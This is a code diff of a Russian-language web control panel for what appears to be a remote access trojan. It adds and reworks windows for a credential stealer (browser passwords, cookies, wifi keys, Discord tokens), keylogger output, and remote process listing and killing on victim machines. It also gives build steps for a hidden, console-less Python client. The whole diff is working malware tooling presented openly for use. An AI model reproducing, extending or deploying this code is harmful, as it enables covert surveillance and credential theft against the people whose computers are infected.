@@ -311,7 +311,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
       <h4>Инструкция по запуску (Python)</h4>
       <p>1. Установи <b>Python 3.10+</b> с python.org (галочка "Add Python to PATH").</p>
       <p>2. Установи зависимости:</p>
-      <pre>pip install websockets opencv-python numpy mss pywin32 sounddevice psutil keyboard pygame requests pycryptodome</pre>
+      <pre>pip install websockets opencv-python numpy mss pywin32 sounddevice psutil keyboard pygame requests pycryptodome Pillow</pre>
       <p>3. Запуск: <code>python имя_файла.py</code></p>
       <p>4. EXE: <code>pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --hidden-import=tkinter --name "client" имя_файла.py</code></p>
     </div>
@@ -533,34 +533,36 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- COMP WINDOW -->
+<!-- COMP WINDOW (ОБНОВЛЕНО) -->
 <div class="win" id="win-comp" style="display:none;">
   <div class="titlebar"><span class="t-text">Компьютер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body" style="overflow-y:auto;">
     <fieldset>
-      <legend>Сведения о компьютере</legend>
-      <p class="effect-desc">выполняется на пк: <b style="color:#fff" id="comp_target">не выбран</b></p>
-      <div style="display:flex; gap:5px; flex-wrap:wrap;">
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_system')">система</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_cpu')">процессор / память</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_disks')">диски</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_net')">сеть</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_procs')">топ процессов</button>
-        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_autorun')">автозапуск</button>
+      <legend>Информация о ПК</legend>
+      <p class="effect-desc">ПК: <b style="color:#fff" id="comp_target">не выбран</b></p>
+      <div style="height:150px; background:#000; border:1px solid var(--border); padding:10px; font-family:monospace; font-size:11px; color:var(--green); overflow-y:auto;" id="sysLog">
+        > Нажми кнопку ниже...
+      </div>
+      <div style="display:flex; gap:5px; flex-wrap:wrap; margin-top:10px;">
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_system')">Система</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_cpu')">CPU / RAM</button>
+        <button class="xp-btn" style="flex:1" onclick="sendCmd('sys_disks')">Диски</button>
       </div>
     </fieldset>
+    
     <fieldset>
-      <legend>Карточка ПК</legend>
-      <p class="effect-desc">пк не выбран</p>
-      <button class="xp-btn" style="width:100%" onclick="sendCmd('sys_ip_geo')">определить ip / geo</button>
-    </fieldset>
-    <fieldset>
-      <legend>Powershell</legend>
-      <div style="display:flex; gap:5px;">
-        <input type="text" class="xp-inp" id="ps_cmd" value="Get-Process | Out-String" style="margin:0;">
-        <button class="xp-btn xp-primary" onclick="sendCmd('ps ' + document.getElementById('ps_cmd').value)">Выполнить</button>
+      <legend>Диспетчер задач</legend>
+      <div style="display:flex; gap:5px; margin-bottom:10px;">
+        <button class="xp-btn" onclick="sendCmd('sys_procs')">Обновить список</button>
+        <button class="xp-btn danger" onclick="killProc()">Убить выбранный</button>
+      </div>
+      <div style="height:200px; background:#000; border:1px solid var(--border); overflow-y:auto;" id="procList">
+        <table class="xp-table" style="font-size:10px;">
+          <thead><tr><th>PID</th><th>Имя процесса</th></tr></thead>
+          <tbody id="procBody"><tr><td colspan="2" style="color:#555; text-align:center;">Нет данных. Нажми "Обновить список"</td></tr></tbody>
+        </table>
       </div>
     </fieldset>
   </div>
@@ -580,12 +582,14 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
         <button class="xp-btn" onclick="sendCmd('kl_stop')">Выключить</button>
         <button class="xp-btn" onclick="sendCmd('kl_clear')">Очистить</button>
       </div>
-      <select style="width:100%; background:#000; color:#fff; padding:5px; border:1px solid var(--border);"><option>лог live</option></select>
+      <div style="height:150px; background:#000; border:1px solid var(--border); padding:10px; font-family:monospace; font-size:11px; color:var(--green); overflow-y:auto;" id="klLog">
+        > Лог клавиш...
+      </div>
     </fieldset>
   </div>
 </div>
 
-<!-- STEALER WINDOW -->
+<!-- STEALER WINDOW (ОБНОВЛЕНО) -->
 <div class="win" id="win-stealer" style="display:none;">
   <div class="titlebar"><span class="t-text">Стиллер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -594,19 +598,13 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     <fieldset>
       <legend>Стиллер</legend>
       <p class="effect-desc">пароли и куки браузеров, wifi, discord-токены, данные о системе.</p>
-      <div style="display:flex; gap:5px;">
+      <div style="display:flex; gap:5px; margin-bottom:10px;">
         <button class="xp-btn" onclick="sendCmd('steal_start')">собрать</button>
         <button class="xp-btn" onclick="sendCmd('steal_clear')">очистить</button>
-        <button class="xp-btn" onclick="sendCmd('steal_download')">скачать отчёт</button>
       </div>
-    </fieldset>
-    <fieldset>
-      <legend>Результаты</legend>
-      <div style="display:flex; gap:5px; margin-bottom:10px;">
-        <input type="text" class="xp-inp" placeholder="фильтр..." style="margin:0;">
-        <select style="background:#000; color:#fff; border:1px solid var(--border);"><option>пароли</option></select>
+      <div style="height:250px; background:#000; border:1px solid var(--border); padding:10px; font-family:monospace; font-size:11px; color:var(--green); overflow-y:auto;" id="stealerLog">
+        > Ожидание...
       </div>
-      <div style="height:200px; background:#000; border:1px solid var(--border);"></div>
     </fieldset>
   </div>
 </div>
@@ -721,6 +719,7 @@ var fpsInterval = null;
 var lastFrameTime = 0;
 var frameCount = 0;
 var currentFps = 0;
+var selectedProcPid = null;
 
 function isOnline(c){
   return c.online === true || c.online === 1 || c.online === '1' ||
@@ -882,6 +881,29 @@ window.uploadAndRun = function() {
     };
     reader.readAsDataURL(file);
 };
+
+// Функции для диспетчера задач
+window.killProc = function() {
+    if (!selectedProcPid) { alert('Выбери процесс в таблице!'); return; }
+    sendCmd('kill_proc ' + selectedProcPid);
+};
+
+function renderProcs(procs) {
+    var tbody = $('procBody');
+    if (!tbody) return;
+    tbody.innerHTML = '';
+    procs.forEach(function(p) {
+        var tr = document.createElement('tr');
+        tr.style.cursor = 'pointer';
+        tr.onclick = function() {
+            document.querySelectorAll('#procBody tr').forEach(function(x){ x.style.background = ''; });
+            tr.style.background = 'var(--panel-2)';
+            selectedProcPid = p.pid;
+        };
+        tr.innerHTML = '<td>' + p.pid + '</td><td>' + p.name + '</td>';
+        tbody.appendChild(tr);
+    });
+}
 
 /* ---------- theme ---------- */
 window.updateGradientPreview = function(){
@@ -1097,6 +1119,23 @@ function handleBlob(blob){
 
 function handleMsg(msg){
   if (!msg || !msg.type) return;
+  
+  // Логи
+  if (msg.type === 'log') {
+      if (msg.client_id === currentClient || !currentClient) {
+          console.log('[LOG]', msg.text);
+          // Пишем в логи в зависимости от того, что пришло
+          if (msg.text.indexOf('=== SYSTEM ===') !== -1 || msg.text.indexOf('URL:') !== -1) {
+              var sl = $('stealerLog'); if (sl) sl.innerText += "\n" + msg.text;
+          } else if (msg.text.indexOf('[KL]') !== -1) {
+              var kl = $('klLog'); if (kl) kl.innerText += "\n" + msg.text;
+          } else if (msg.text.indexOf('OS:') !== -1 || msg.text.indexOf('CPU:') !== -1) {
+              var cl = $('sysLog'); if (cl) cl.innerText += "\n" + msg.text;
+          }
+      }
+      return;
+  }
+
   switch (msg.type) {
     case 'clients':
       lastClientsData = Array.isArray(msg.clients) ? msg.clients : [];
@@ -1114,8 +1153,8 @@ function handleMsg(msg){
       if (msg.client_id) pendingMicOwner[msg.client_id] = true;
       (function(id){ setTimeout(function(){ delete pendingMicOwner[id]; }, 2000); })(msg.client_id);
       break;
-    case 'log':
-      if (msg.client_id === currentClient || !currentClient) console.log('[LOG]', msg.text);
+    case 'proc_list':
+      if (msg.client_id === currentClient) renderProcs(msg.procs);
       break;
     case 'message':
       if (msg.client_id === currentClient) console.log('[CHAT]', msg.text);
